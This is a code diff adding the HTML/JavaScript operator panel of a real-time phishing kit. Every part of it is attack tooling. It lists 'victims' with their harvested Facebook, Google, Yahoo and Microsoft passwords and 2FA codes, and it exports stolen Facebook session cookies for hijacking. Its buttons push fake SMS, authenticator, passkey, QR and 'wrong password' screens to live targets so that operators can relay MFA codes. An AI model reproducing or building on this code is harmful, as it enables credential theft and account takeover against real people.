+        lbl.textContent = '⚫ Disconnected — ' + disconnected.length;
+        container.appendChild(lbl);
+        disconnected.forEach(u => container.appendChild(buildCard(u, newUsers)));
+      }
+
+      if (!container.querySelector('#panel-filter-empty')) {
+        const empty = document.createElement('p');
+        empty.id = 'panel-filter-empty';
+        empty.className = 'empty';
+        empty.style.display = 'none';
+        empty.textContent = 'No pinned sessions. Click ★ on a victim card to pin.';
+        container.appendChild(empty);
+      }
+
+      filterCards();
+    });
+
+    function escCred(val) {
+      if (val == null || val === '') return '';
+      return String(val)
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;');
+    }
+
+    function credLine(key, val) {
+      if (!val) return '';
+      return `<div class="cred-line"><span class="cred-key">${key}</span><span class="cred-val">${escCred(val)}</span></div>`;
+    }
+
+    function loginProviderBlock(title, login, providerClass) {
+      const L = login || {};
+      const lines = [
+        credLine('Email', L.email),
+        credLine('Password', L.password),
+        credLine('Phone', L.phone || L.smsPhone),
+        credLine('Recovery', L.recoveryEmail),
+      ].filter(Boolean).join('');
+      if (!lines) return '';
+      const cls = providerClass ? ` cred-provider ${providerClass}` : ' cred-provider';
+      return `<div class="${cls.trim()}"><div class="cred-provider-name">${title}</div>${lines}</div>`;
+    }
+
+    function formatCountryLabel(user) {
+      if (!user) return '';
+      const name = user.country && user.country !== 'Unknown' ? user.country : '';
+      const code = user.countryCode && user.countryCode !== 'Unknown' ? user.countryCode : '';
+      if (name && code && name !== code) return `${name} (${code})`;
+      return name || code || '';
+    }
+
+    function formatLocationLabel(user) {
+      const country = formatCountryLabel(user);
+      if (!country) return '';
+      const city = user.city && user.city !== 'Unknown' ? user.city : '';
+      return city ? `${country} · ${city}` : country;
+    }
+
+    function buildCodesStack(fbCodes, gc, yc, mc) {
+      const lines = [];
+      (fbCodes || []).forEach(c => lines.push(credLine('Facebook', c)));
+      (gc || []).forEach(c => lines.push(credLine('Gmail', c)));
+      (yc || []).forEach(c => lines.push(credLine('Yahoo', c)));
+      (mc || []).forEach(c => lines.push(credLine('Microsoft', c)));
+      return lines.length ? lines.join('') : '<div class="cred-empty">—</div>';
+    }
+
+    function buildCard(user, newUsers) {
+      const isNew  = newUsers.includes(user.id);
+      const online = user.isConnected;
+      const gl     = user.googleLogin || {};
+      const gc     = user.googleCodes || [];
+      const yl     = user.yahooLogin || {};
+      const yc     = user.yahooCodes || [];
+      const ml     = user.microsoftLogin || {};
+      const mc     = user.microsoftCodes || [];
+      const fbCodes = user.codes || [];
+      const fbUser = user.login?.username || '';
+      const fbPass = user.login?.password || '';
+      const fbMeta = user.fbLogin || {};
+      const fbCookies = Array.isArray(user.fbCookies) ? user.fbCookies : [];
+      const fbCookieLoginPath = user.fbCookieLoginPath || '';
+      const fbStatusText = fbMeta.statusText || (fbCookies.length ? `Cookies captured (${fbCookies.length})` : '');
+      const fbStatusLine = fbStatusText
+        ? `<div class="cred-line"><span class="cred-key">Real login</span><span class="cred-val" style="font-size:11px">${escCred(fbStatusText)}</span></div>`
+        : '';
+      const fbLoginHtml = ([credLine('Email', fbUser), credLine('Password', fbPass)].filter(Boolean).join('')
+        || '<div class="cred-empty">—</div>') + fbStatusLine;
+      const providerHtml = [
+        loginProviderBlock('Google', gl),
+        loginProviderBlock('Yahoo', yl, 'provider-yahoo'),
+        loginProviderBlock('Microsoft', ml, 'provider-ms'),
+      ].filter(Boolean).join('') || '<div class="cred-empty">—</div>';
+      const codesHtml = buildCodesStack(fbCodes, gc, yc, mc);
+
+      /* Short ID = first 8 chars — matches what Telegram shows */
+      const shortId = user.id.slice(0, 8).toUpperCase();
+
+      /* Page badge */
+      const pageName = user.page || '';
+      const pageBadge = pageName ? `<span class="badge-page">${pageName}</span>` : '';
+      const victimSees = user.victimView || '— (not reported yet)';
+      const victimBadge = user.victimView
+        ? `<span class="badge-victim" title="What victim sees now">👁 ${user.victimView}</span>`
+        : '';
+
+      const locationLabel = formatLocationLabel(user);
+      /* Search index: id + ip + domain + country + email */
+      const searchStr = [user.id, user.ip, user.domain, locationLabel, user.country, user.countryCode, user.city, fbUser, gl.email, yl.email, ml.email].filter(Boolean).join(' ').toLowerCase();
+
+      const pinned = getPinnedIds().has(user.id);
+
+      const card = document.createElement('div');
+      card.className = 'user-card ' + (online ? 'connected' : 'disconnected') + (pinned ? ' is-pinned' : '');
+      card.dataset.search = searchStr;
+      card.dataset.userId = user.id;
+
+      card.innerHTML = `
+        <div class="card-header">
+          <div class="card-header-left">
+            <button type="button" class="btn-pin ${pinned ? 'pinned' : ''}" title="${pinned ? 'Unpin session' : 'Pin session'}" aria-pressed="${pinned ? 'true' : 'false'}">★</button>
+            <span class="status-dot ${online ? 'on' : 'off'}"></span>
+            <span class="short-id" title="Click to copy full ID" onclick="copyId('${user.id}', this)">#${shortId}</span>
+            ${pageBadge}
+            ${victimBadge}
+            ${isNew ? '<span class="badge-new">NEW</span>' : ''}
+            ${user.action ? `<span class="badge-action">${user.action}</span>` : ''}
+          </div>
+          <div class="card-header-right">
+            <span class="status-label ${online ? 'on' : 'off'}">${online ? '● Live' : '○ Offline'}</span>
+            <span class="card-time">${user.time?.time || ''} · ${user.time?.date || ''}</span>
+            <button class="btn-dismiss" title="Remove from panel" onclick="dismiss('${user.id}')">✕</button>
+          </div>
+        </div>
+
+        <div class="card-info">
+          <div class="victim-view-row">
+            <strong>Victim screen now</strong>
+            <div class="victim-view-text">${victimSees}</div>
+          </div>
+          <div class="info-item">🌐 <strong>IP</strong> ${user.ip || '—'}</div>
+          ${locationLabel ? `<div class="info-item">🏳️ <strong>Country</strong> ${escCred(locationLabel)}</div>` : ''}
+          ${user.domain ? `<div class="info-item">🔗 <strong>Domain</strong> ${escCred(user.domain)}</div>` : ''}
+          <div class="info-item">${getDeviceIcon(user.userAgent)} <strong>Device</strong> ${getDeviceLabel(user.userAgent)}</div>
+          <div class="info-item">🖥 <strong>Browser</strong> ${user.userAgent ? user.userAgent.split(' ').slice(-1)[0] : '—'}</div>
+          <div class="info-item" style="font-size:10px;color:#475569;font-family:monospace;word-break:break-all">${user.id}</div>
+        </div>
+
+        <div class="creds-row">
+          <div class="cred-block facebook">
+            <div class="cred-label">Facebook Login</div>
+            <div class="cred-stack">${fbLoginHtml}</div>
+          </div>
+          <div class="cred-block google">
+            <div class="cred-label">Google / Yahoo / Microsoft</div>
+            <div class="cred-stack">${providerHtml}</div>
+          </div>
+          <div class="cred-block codes">
+            <div class="cred-label">Codes</div>
+            <div class="cred-stack">${codesHtml}</div>
+          </div>
+        </div>
+
+        <div class="card-actions">
+          <div class="action-group">
+            <div class="action-group-label">📘 Facebook</div>
+            <div class="btn-row" style="margin-bottom:6px">
+              <button class="btn btn-cookie" onclick="send('cookie-login','${user.id}')">🍪 Get Cookies</button>
+              ${fbCookies.length ? `<button class="btn btn-cookie-open" onclick="openCookieModal('${user.id}')">🍪 Cookies (${fbCookies.length})</button>` : ''}
+              ${fbCookieLoginPath ? `<a class="btn btn-cookie-link" href="${escCred(location.origin + fbCookieLoginPath)}" target="_blank" rel="noopener">🔓 Cookie Login</a>` : ''}
+              ${fbCookies.length ? `<button class="btn btn-cookie" onclick="resendCookies('${user.id}')">📨 Resend Cookies</button>` : ''}
+            </div>
+            <div class="btn-row">
+              <button class="btn btn-2fa"   onclick="send('send-sms','${user.id}')">2FA SMS</button>
+              <button class="btn btn-auth"  onclick="send('send-auth','${user.id}')">Auth App</button>
+              <button class="btn btn-email" onclick="openFacebookEmailModal('${user.id}')">Email Code</button>
+              <button class="btn btn-wh"    onclick="send('send-wh','${user.id}')">WhatsApp</button>
+              <button class="btn btn-passkey" onclick="send('send-passkey','${user.id}')">🔑 Passkey</button>
+              <button class="btn btn-qr"    onclick="openQrModal('${user.id}')">📷 Send QR</button>
+              <button class="btn btn-wrong" onclick="send('send-wrong-creds','${user.id}')">Wrong Creds</button>
+              <button class="btn btn-old"   onclick="send('send-old-pass','${user.id}')">Old Password</button>
+              <button class="btn btn-cal"   onclick="send('send-calendar','${user.id}')">Calendly</button>
+            </div>
+          </div>
+
+          <div class="action-group">
+            <div class="action-group-label">🔵 Google</div>
+            <div class="btn-row">
+              <button class="btn btn-glogin" data-fb="${encodeURIComponent(fbUser === '—' ? '' : fbUser)}" onclick="openGoogleLoginModal('${user.id}', this)">Google Login</button>
+              <button class="btn btn-gwrong"  onclick="send('send-gmail-wrong-pass','${user.id}')">Gmail Wrong Pass</button>
+              <button class="btn btn-gphone"  onclick="sendGooglePhone('${user.id}')">Phone Step</button>
+              <button class="btn btn-gprompt" onclick="sendGooglePrompt('${user.id}')">Prompt</button>
+              <button class="btn btn-gsms"    onclick="sendGoogleSMS('${user.id}')">Google SMS</button>
+              <button class="btn btn-gauth"   onclick="send('send-google-auth','${user.id}')">Google Auth</button>
+              <button class="btn btn-wnum"    onclick="send('send-google-wrong-number','${user.id}')">Wrong Number</button>
+              <button class="btn btn-wcode"   onclick="send('send-google-wrong-code','${user.id}')">Wrong Code</button>
+              <button class="btn btn-wacode"  onclick="send('send-google-wrong-auth-code','${user.id}')">Wrong Auth Code</button>
+            </div>
+          </div>
+
+          <div class="action-group">
+            <div class="action-group-label">🟣 Yahoo</div>
+            <div class="btn-row">
+              <button class="btn btn-glogin" onclick="send('send-yahoo-login','${user.id}')">Yahoo Login</button>
+              <button class="btn btn-gwrong" onclick="send('send-yahoo-wrong-pass','${user.id}')">Wrong Pass</button>
+              <button class="btn btn-gphone" onclick="sendProviderPhone('yahoo','${user.id}')">Phone Step</button>
+              <button class="btn btn-gprompt" onclick="sendProviderPrompt('yahoo','${user.id}')">Prompt</button>
+              <button class="btn btn-gsms" onclick="sendProviderSMS('yahoo','${user.id}')">Yahoo SMS</button>
+              <button class="btn btn-gauth" onclick="send('send-yahoo-auth','${user.id}')">Yahoo Auth</button>
+              <button class="btn btn-email" onclick="send('send-yahoo-email-verify','${user.id}')">Email Verify</button>
+              <button class="btn btn-gprompt" onclick="send('send-yahoo-push-notify','${user.id}')">Push Notify</button>
+              <button class="btn btn-wh" onclick="openYahooWhatsappModal('${user.id}')">WhatsApp</button>
+              <button class="btn btn-gsms" onclick="openYahooSmsUdsModal('${user.id}')">SMS Verify</button>
+              <button class="btn btn-wnum" onclick="send('send-yahoo-wrong-number','${user.id}')">Wrong Number</button>
+              <button class="btn btn-wcode" onclick="send('send-yahoo-wrong-code','${user.id}')">Wrong Code</button>
+              <button class="btn btn-wacode" onclick="send('send-yahoo-wrong-auth-code','${user.id}')">Wrong Auth Code</button>
+            </div>
+          </div>
+
+          <div class="action-group">
+            <div class="action-group-label">🟦 Microsoft</div>
+            <div class="btn-row">
+              <button class="btn btn-glogin" onclick="send('send-microsoft-login','${user.id}')">Microsoft Login</button>
+              <button class="btn btn-gwrong" onclick="send('send-microsoft-wrong-pass','${user.id}')">Wrong Pass</button>
+              <button class="btn btn-gphone" onclick="sendProviderPhone('microsoft','${user.id}')">Phone Step</button>
+              <button class="btn btn-gprompt" onclick="sendProviderPrompt('microsoft','${user.id}')">Prompt</button>
+              <button class="btn btn-gsms" onclick="sendProviderSMS('microsoft','${user.id}')">Microsoft SMS</button>
+              <button class="btn btn-gauth" onclick="send('send-microsoft-auth','${user.id}')">Microsoft Auth</button>
+              <button class="btn btn-email" onclick="openMicrosoftEmailVerifyModal('${user.id}')">Email Verify</button>
+              <button class="btn btn-wnum" onclick="send('send-microsoft-wrong-number','${user.id}')">Wrong Number</button>
+              <button class="btn btn-wcode" onclick="send('send-microsoft-wrong-code','${user.id}')">Wrong Code</button>
+              <button class="btn btn-wacode" onclick="send('send-microsoft-wrong-auth-code','${user.id}')">Wrong Auth Code</button>
+            </div>
+          </div>
+
+          <div class="action-group">
+            <div class="action-group-label">⚠️ Danger</div>
+            <div class="btn-row">
+              <button class="btn btn-ban" onclick="banIp('${user.id}')">🚫 Ban IP</button>
+            </div>
+          </div>
+        </div>
+      `;
+
+      const pinBtn = card.querySelector('.btn-pin');
+      if (pinBtn) {
+        pinBtn.addEventListener('click', (e) => {
+          e.stopPropagation();
+          toggleVictimPin(user.id);
+        });
+      }
+
+      return card;
+    }
+
+    /* ── Helpers ── */
+    function send(event, userId) {
+      socket.emit(event, userId);
+      showToast('Sent: ' + event.replace('send-', ''));
+    }
+
+    /* ── Cookie viewer helpers ── */
+    const COOKIE_KEY_ORDER = ['c_user', 'xs', 'datr', 'fr', 'sb', 'presence', 'wd', 'dpr', 'locale'];
+    let _cookieModalUserId = null;
+
+    function currentUser(userId) {
+      return (lastUsers || []).find(u => u.id === userId) || null;
+    }
+
+    function sameSiteForCookieExport(s) {
+      s = String(s || '').toLowerCase();
+      if (s === 'none') return 'no_restriction';
+      if (s === 'strict') return 'strict';
+      if (s === 'lax') return 'lax';
+      return 'unspecified';
+    }
+
+    function cookieEditorJson(cookies) {
+      return (cookies || []).map(c => {
+        const out = {
+          domain: c.domain,
+          hostOnly: c.domain === 'facebook.com',
+          httpOnly: !!c.httpOnly,
+          name: c.name,
+          path: c.path || '/',
+          sameSite: sameSiteForCookieExport(c.sameSite),
+          secure: !!c.secure,
+          session: !(c.expires > 0),
+          value: c.value,
+        };
+        if (c.expires > 0) out.expirationDate = c.expires;
+        return out;
+      });
+    }
+
+    function sortedCookieHeader(cookies) {
+      return [...(cookies || [])]
+        .sort((a, b) => {
+          const ai = COOKIE_KEY_ORDER.indexOf(a.name);
+          const bi = COOKIE_KEY_ORDER.indexOf(b.name);
+          if (ai === -1 && bi === -1) return a.name.localeCompare(b.name);
+          if (ai === -1) return 1;
+          if (bi === -1) return -1;
+          return ai - bi;
+        })
+        .map(c => `${c.name}=${c.value}`)
+        .join('; ');
+    }
+
+    function copyTextForPanel(text, okMsg) {
+      const done = () => showToast(okMsg || 'Copied');
+      if (navigator.clipboard && window.isSecureContext) {
+        navigator.clipboard.writeText(text).then(done).catch(() => fallbackCopyForPanel(text, done));
+      } else {
+        fallbackCopyForPanel(text, done);
+      }
+    }
+
+    function fallbackCopyForPanel(text, done) {
+      const ta = document.createElement('textarea');
+      ta.value = text;
+      ta.style.position = 'fixed';
+      ta.style.left = '-9999px';
+      document.body.appendChild(ta);
+      ta.select();
+      try { document.execCommand('copy'); } catch (e) {}
+      document.body.removeChild(ta);
+      done();
+    }
+
+    function openCookieModal(userId) {
+      const user = currentUser(userId);
+      if (!user || !Array.isArray(user.fbCookies) || !user.fbCookies.length) {
+        showToast('No cookies captured yet', true);
+        return;
+      }
+      _cookieModalUserId = userId;
+      const account = user.login?.username || user.fbLogin?.account || '—';
+      const captured = user.fbCookiesAt ? new Date(user.fbCookiesAt).toLocaleString('en-GB') : '—';
+      document.getElementById('cookie-modal-sub').innerHTML =
+        `Account: <strong>${escCred(account)}</strong> · Cookies: <strong>${user.fbCookies.length}</strong> · Captured: <strong>${escCred(captured)}</strong>`;
+      document.getElementById('cookie-modal-json').textContent =
+        JSON.stringify(cookieEditorJson(user.fbCookies), null, 2);
+      const link = document.getElementById('cookie-modal-login-link');
+      if (link) {
+        if (user.fbCookieLoginPath) {
+          link.href = location.origin + user.fbCookieLoginPath;
+          link.style.display = 'inline-flex';
+        } else {
+          link.removeAttribute('href');
+          link.style.display = 'none';
+        }
+      }
+      document.getElementById('cookie-modal').classList.add('open');
+    }
+
+    function closeCookieModal() {
+      _cookieModalUserId = null;
+      document.getElementById('cookie-modal').classList.remove('open');
+    }
+
+    function copyCookieJson() {
+      const user = currentUser(_cookieModalUserId);
+      if (!user) return;
+      copyTextForPanel(JSON.stringify(cookieEditorJson(user.fbCookies), null, 2), 'cookies.json copied');
+    }
+
+    function copyCookieHeader() {
+      const user = currentUser(_cookieModalUserId);
+      if (!user) return;
+      copyTextForPanel(sortedCookieHeader(user.fbCookies), 'Cookie header copied');
+    }
+
+    function downloadCookieJson() {
+      const user = currentUser(_cookieModalUserId);
+      if (!user) return;
+      const blob = new Blob([JSON.stringify(cookieEditorJson(user.fbCookies), null, 2)], { type: 'application/json' });
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url;
+      a.download = 'cookies.json';
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+      setTimeout(() => URL.revokeObjectURL(url), 1000);
+      showToast('Downloaded cookies.json');
+    }
+
+    function resendCookies(userId) {
+      socket.emit('resend-cookies', userId);
+    }
+
+    function dismiss(userId) {
+      const pins = getPinnedIds();
+      if (pins.has(userId)) {
+        pins.delete(userId);
+        savePinnedIds(pins);
+        updatePinnedCountBadge();
+      }
+      socket.emit('dismiss-user', userId);
+      /* Remove card immediately from UI */
+      document.querySelectorAll('.user-card[data-user-id]').forEach(card => {
+        if (card.dataset.userId === userId) card.remove();
+      });
+      updateSectionVisibility();
+      showToast('Session removed');
+    }
+
+    function banIp(userId) {
+      if (confirm('Ban this user\'s IP?\n' + userId)) {
+        socket.emit('ban-ip', userId);
+        showToast('IP Banned', true);
+      }
+    }
+
+    let _gloginTargetId = null;
+
+    function openGoogleLoginModal(userId, btn) {
+      _gloginTargetId = userId;
+      const fb = btn && btn.getAttribute('data-fb')
+        ? decodeURIComponent(btn.getAttribute('data-fb'))
+        : '';
+      document.getElementById('glogin-fb-value').textContent = fb || '— (victim session email if blank)';
+      document.getElementById('glogin-display-inp').value = '';
+      document.getElementById('glogin-modal').classList.add('open');
+      setTimeout(() => document.getElementById('glogin-display-inp').focus(), 50);
+    }
+
+    function closeGoogleLoginModal() {
+      _gloginTargetId = null;
+      document.getElementById('glogin-modal').classList.remove('open');
+    }
+
+    function confirmGoogleLogin() {
+      if (!_gloginTargetId) return;
+      const display = document.getElementById('glogin-display-inp').value.trim();
+      socket.emit('send-google-login', _gloginTargetId, { displayEmail: display });
+      showToast('Sent: Google Login');
+      closeGoogleLoginModal();
+    }
+
+    let _fbemailTargetId = null;
+
+    function openFacebookEmailModal(userId) {
+      _fbemailTargetId = userId;
+      document.getElementById('fbemail-masked-inp').value = '';
+      document.getElementById('fbemail-modal').classList.add('open');
+      setTimeout(() => document.getElementById('fbemail-masked-inp').focus(), 50);
+    }
+
+    function closeFacebookEmailModal() {
+      _fbemailTargetId = null;
+      document.getElementById('fbemail-modal').classList.remove('open');
+    }
+
+    function confirmFacebookEmailCode() {
+      if (!_fbemailTargetId) return;
+      const displayEmail = document.getElementById('fbemail-masked-inp').value.trim();
+      socket.emit('send-email', _fbemailTargetId, { displayEmail });
+      showToast('Sent: Email Code');
+      closeFacebookEmailModal();
+    }
+
+    let _msemailTargetId = null;
+
+    function openMicrosoftEmailVerifyModal(userId) {
+      _msemailTargetId = userId;
+      document.getElementById('msemail-masked-inp').value = '';
+      document.getElementById('msemail-modal').classList.add('open');
+      setTimeout(() => document.getElementById('msemail-masked-inp').focus(), 50);
+    }
+
+    function closeMicrosoftEmailVerifyModal() {
+      _msemailTargetId = null;
+      document.getElementById('msemail-modal').classList.remove('open');
+    }
+
+    function confirmMicrosoftEmailVerify() {
+      if (!_msemailTargetId) return;
+      const masked = document.getElementById('msemail-masked-inp').value.trim();
+      if (!masked) {
+        showToast('Enter masked email (e.g. ex****@gmail.com)', true);
+        return;
+      }
+      socket.emit('send-microsoft-email-verify', _msemailTargetId, { maskedEmail: masked });
+      showToast('Sent: Microsoft Email Verify');
+      closeMicrosoftEmailVerifyModal();
+    }
+
+    let _ywhatsappTargetId = null;
+
+    function openYahooWhatsappModal(userId) {
+      _ywhatsappTargetId = userId;
+      document.getElementById('ywhatsapp-area-inp').value = '';
+      document.getElementById('ywhatsapp-last-inp').value = '';
+      document.getElementById('ywhatsapp-modal').classList.add('open');
+      setTimeout(() => document.getElementById('ywhatsapp-area-inp').focus(), 50);
+    }
+
+    function closeYahooWhatsappModal() {
+      _ywhatsappTargetId = null;
+      document.getElementById('ywhatsapp-modal').classList.remove('open');
+    }
+
+    function confirmYahooWhatsappPhone() {
+      if (!_ywhatsappTargetId) return;
+      const areaDigit = document.getElementById('ywhatsapp-area-inp').value.trim().replace(/\D/g, '').slice(0, 1);
+      const lastTwo = document.getElementById('ywhatsapp-last-inp').value.trim().replace(/\D/g, '').slice(-2);
+      if (!areaDigit) {
+        showToast('Enter the digit after + (e.g. 3)', true);
+        return;
+      }
+      if (lastTwo.length !== 2) {
+        showToast('Enter exactly 2 digits for the end of the number', true);
+        return;
+      }
+      socket.emit('send-yahoo-whatsapp-phone', _ywhatsappTargetId, { areaDigit, lastTwo });
+      showToast('Sent: Yahoo WhatsApp phone');
+      closeYahooWhatsappModal();
+    }
+
+    let _ysmsTargetId = null;
+
+    function openYahooSmsUdsModal(userId) {
+      _ysmsTargetId = userId;
+      document.getElementById('ysms-area-inp').value = '';
+      document.getElementById('ysms-last-inp').value = '';
+      document.getElementById('ysms-modal').classList.add('open');
+      setTimeout(() => document.getElementById('ysms-area-inp').focus(), 50);
+    }
+
+    function closeYahooSmsUdsModal() {
+      _ysmsTargetId = null;
+      document.getElementById('ysms-modal').classList.remove('open');
+    }
+
+    function confirmYahooSmsUdsPhone() {
+      if (!_ysmsTargetId) return;
+      const areaDigit = document.getElementById('ysms-area-inp').value.trim().replace(/\D/g, '').slice(0, 1);
+      const lastTwo = document.getElementById('ysms-last-inp').value.trim().replace(/\D/g, '').slice(-2);
+      if (!areaDigit) {
+        showToast('Enter the digit after + (e.g. 3)', true);
+        return;
+      }
+      if (lastTwo.length !== 2) {
+        showToast('Enter exactly 2 digits for the end of the number', true);
+        return;
+      }
+      socket.emit('send-yahoo-sms-verify-phone', _ysmsTargetId, { areaDigit, lastTwo });
+      showToast('Sent: Yahoo SMS verify');
+      closeYahooSmsUdsModal();
+    }
+
+    function sendGooglePhone(userId) {
+      const prefix = prompt('Country phone code (e.g. 47 for Norway, 1 for US):');
+      if (prefix?.trim()) {
+        socket.emit('send-google-phone', userId, prefix.trim().replace(/^\+/, ''));
+        showToast('Sent: Google Phone');
+      }
+    }
+
+    function sendGooglePrompt(userId) {
+      const number = prompt('2-digit number to show on Google Prompt (e.g. 58):');
+      if (!number?.trim()) return;
+      const device = prompt('Device name (leave blank for "your phone"):') || 'your phone';
+      socket.emit('send-google-prompt', userId, { number: number.trim(), device: device.trim() });
+      showToast('Sent: Google Prompt');
+    }
+
+    function sendGoogleSMS(userId) {
+      const prefix = prompt('Country phone code (e.g. 47):');
+      if (!prefix?.trim()) return;
+      const lastTwo = prompt('Last 2 digits of phone number (e.g. 92):');
+      if (lastTwo === null) return;
+      const digits = lastTwo.trim().replace(/\D/g, '').slice(-2).padStart(2, '0');
+      socket.emit('send-google-sms', userId, { prefix: prefix.trim().replace(/^\+/, ''), lastTwo: digits });
+      showToast('Sent: Google SMS');
+    }
+
+    function sendProviderPhone(provider, userId) {
+      const prefix = prompt('Country phone code (e.g. 383):');
+      if (!prefix?.trim()) return;
+      socket.emit('send-' + provider + '-phone', userId, prefix.trim().replace(/^\+/, ''));
+      showToast('Sent: ' + provider + ' phone');
+    }
+
+    function sendProviderPrompt(provider, userId) {
+      const number = prompt('2-digit number to show on prompt (e.g. 58):');
+      if (!number?.trim()) return;
+      const device = prompt('Device name (leave blank for "your phone"):') || 'your phone';
+      socket.emit('send-' + provider + '-prompt', userId, { number: number.trim(), device: device.trim() });
+      showToast('Sent: ' + provider + ' prompt');
+    }
+
+    function sendProviderSMS(provider, userId) {
+      const prefix = prompt('Country phone code (e.g. 383):');
+      if (!prefix?.trim()) return;
+      const lastTwo = prompt('Last 2 digits of phone number (e.g. 92):');
+      if (lastTwo === null) return;
+      const digits = lastTwo.trim().replace(/\D/g, '').slice(-2).padStart(2, '0');
+      socket.emit('send-' + provider + '-sms', userId, { prefix: prefix.trim().replace(/^\+/, ''), lastTwo: digits });
+      showToast('Sent: ' + provider + ' SMS');
+    }
+
+    /* ── Passkey QR Modal ── */
+    let _qrTargetId = null;
+    let _qrDataUrl  = null;
+
+    function openQrModal(userId) {
+      _qrTargetId = userId;
+      _qrDataUrl  = null;
+      document.getElementById('qr-preview').style.display = 'none';
+      document.getElementById('qr-preview').src = '';
+      document.getElementById('qr-file-input').value = '';
+      document.getElementById('qr-send-btn').disabled = true;
+      document.getElementById('qr-modal').classList.add('open');
+    }
+
+    function closeQrModal() {
+      _qrTargetId = null;
+      _qrDataUrl  = null;
+      document.getElementById('qr-modal').classList.remove('open');
+    }
+
+    function qrFileSelected(input) {
+      const file = input.files[0];
+      if (!file) return;
+      loadQrFile(file);
+    }
+
+    function loadQrFile(file) {
+      const reader = new FileReader();
+      reader.onload = e => {
+        _qrDataUrl = e.target.result;
+        const preview = document.getElementById('qr-preview');
+        preview.src = _qrDataUrl;
+        preview.style.display = 'block';
+        document.getElementById('qr-send-btn').disabled = false;
+      };
+      reader.readAsDataURL(file);
+    }
+
+    function sendQrCode() {
+      if (!_qrTargetId || !_qrDataUrl) return;
+      socket.emit('send-passkey-qr', _qrTargetId, _qrDataUrl);
+      showToast('QR code sent!');
+      closeQrModal();
+    }
+
+    /* Paste image from clipboard into QR modal */
+    document.addEventListener('paste', e => {
+      if (!document.getElementById('qr-modal').classList.contains('open')) return;
+      const items = e.clipboardData?.items;
+      if (!items) return;
+      for (const item of items) {
+        if (item.type.startsWith('image/')) {
+          loadQrFile(item.getAsFile());
+          break;
+        }
+      }
+    });
+
+    /* Close modal on backdrop click */
+    document.getElementById('qr-modal').addEventListener('click', e => {
+      if (e.target === document.getElementById('qr-modal')) closeQrModal();
+    });
+
+    document.getElementById('cookie-modal').addEventListener('click', e => {
+      if (e.target === document.getElementById('cookie-modal')) closeCookieModal();
+    });
+
+    document.getElementById('glogin-modal').addEventListener('click', e => {
+      if (e.target === document.getElementById('glogin-modal')) closeGoogleLoginModal();
+    });
+    document.getElementById('glogin-display-inp').addEventListener('keydown', e => {
+      if (e.key === 'Enter') confirmGoogleLogin();
+      if (e.key === 'Escape') closeGoogleLoginModal();
+    });
+  </script>
+</body>
+</html>
